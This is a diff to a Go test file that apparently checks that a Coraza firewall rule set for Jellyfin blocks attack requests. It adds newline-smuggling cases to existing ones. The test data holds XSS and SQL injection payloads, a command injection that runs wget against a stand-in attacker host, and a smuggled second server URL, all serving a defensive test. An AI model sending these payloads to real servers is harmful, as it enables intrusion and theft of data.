@@ -901,6 +901,12 @@ func TestTheJellyfinSetKeepsTheAttacks(t *testing.T) {
 		{1, jfRequest{"POST", "/Videos/" + g.id() + "/Subtitles", js, vwJSON(map[string]any{"Data": "<script>alert(1)</script>", "Format": "srt"}), false, c}},
 		{1, jfRequest{"POST", "/Videos/" + g.id() + "/Subtitles", js, vwJSON(map[string]any{"Data": base64.StdEncoding.EncodeToString([]byte(jfSRT)),
 			"data": "x' UNION SELECT Password FROM Users--", "Format": "srt"}), false, c}},
+		// Coraza's ^ and $ match at every line, so a line break must not
+		// pass a value off as one of the clients' shapes.
+		{1, jfRequest{"POST", "/Videos/" + g.id() + "/Subtitles", js, vwJSON(map[string]any{"Data": "QUFB\n<script>alert(1)</script>", "Format": "srt"}), false, c}},
+		{1, jfRequest{"GET", "/Reports/Items?" + jfReport(g.id(), "ReportColumns", "Name\n;wget attacker.example/x"), "", "", false, c}},
+		{1, jfRequest{"POST", jfMusicBrainz, js, vwJSON(map[string]any{"Server": "https://musicbrainz.example.org\nhttp://192.0.2.7:5000/x", "RateLimit": "1"}), false, c}},
+		{2, jfRequest{"POST", "/Sessions/Playing/Progress", js, vwJSON(map[string]any{"ItemId": "a);(b);(c);(d);(e);(f\n", "MediaSourceId": "a);(b);(c);(d);(e);(f\n"}), false, c}},
 	}
 	segment := jfRequest{"GET", "/videos/" + g.id() + "/hls1/main/1.ts?MediaSourceId=" + g.id(), "", "", false, roku}
 	for pl := 1; pl <= 4; pl++ {
